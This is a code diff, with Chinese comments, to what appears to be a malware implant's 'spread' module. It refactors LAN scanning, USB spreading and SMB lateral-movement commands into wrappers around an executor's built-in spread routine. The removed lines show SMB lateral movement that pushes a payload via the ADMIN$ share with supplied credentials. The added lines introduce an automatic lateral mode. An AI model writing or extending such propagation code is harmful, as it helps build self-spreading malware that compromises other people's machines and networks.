@@ -3,42 +3,29 @@
 
 # ---------------------------------------------------------------- 横向传播 --
 _PACK_SPREAD = r'''
-import os, socket, struct, threading, subprocess, shutil
+"""传播能力包：薄封装，复用执行器内置的 spread 实现（避免重复实现）。"""
+
+def _run(ex, args, emit, mode):
+    a = dict(args or {})
+    a["mode"] = mode
+    ex._cmd_spread(a, emit)
+
 
 def _lan(ex, args, emit):
-    from . import ops  # 本体自带
-    cidr = args.get("cidr") or None
-    timeout = float(args.get("timeout") or 0.6)
-    res = ops.lan_scan(cidr=cidr, timeout=timeout)
-    lines = ["本机 %s  网段 %s  存活 %d 台"
-             % (res["local_ip"], res["segment"], len(res["hosts"])), ""]
-    for h in res["hosts"]:
-        lines.append("%-15s  开放: %s"
-                     % (h["ip"], ",".join(str(p) for p in h["ports"])))
-    emit(("\n".join(lines) + "\n").encode())
+    _run(ex, args, emit, "lan")
 
 
 def _usb(ex, args, emit):
-    from . import ops
-    msg = ops.usb_spread(poll=int(args.get("poll") or 30))
-    emit((msg + "\n").encode())
+    _run(ex, args, emit, "usb")
 
 
 def _smb(ex, args, emit):
-    from . import ops
-    host = args.get("host")
-    if not host:
-        emit("缺少 host=<IP>\n".encode(), status=3)
-        return
-    res = ops.smb_lateral(host, user=args.get("user", ""),
-                          password=args.get("pass", ""),
-                          payload=args.get("payload") or None,
-                          share=args.get("share") or "ADMIN$")
-    lines = ["SMB 横向 %s -> %s" % (host, "成功" if res["ok"] else "失败")]
-    for name, rc, out in res["steps"]:
-        lines.append("  [%s] rc=%s %s" % (name, rc, out))
-    emit(("\n".join(lines) + "\n").encode(), status=0 if res["ok"] else 3)
+    _run(ex, args, emit, "smb")
 
 
-COMMANDS = {"lan": _lan, "usb": _usb, "smb": _smb}
+def _lateral(ex, args, emit):
+    _run(ex, args, emit, "auto")
+
+
+COMMANDS = {"lan": _lan, "usb": _usb, "smb": _smb, "lateral": _lateral}
 '''
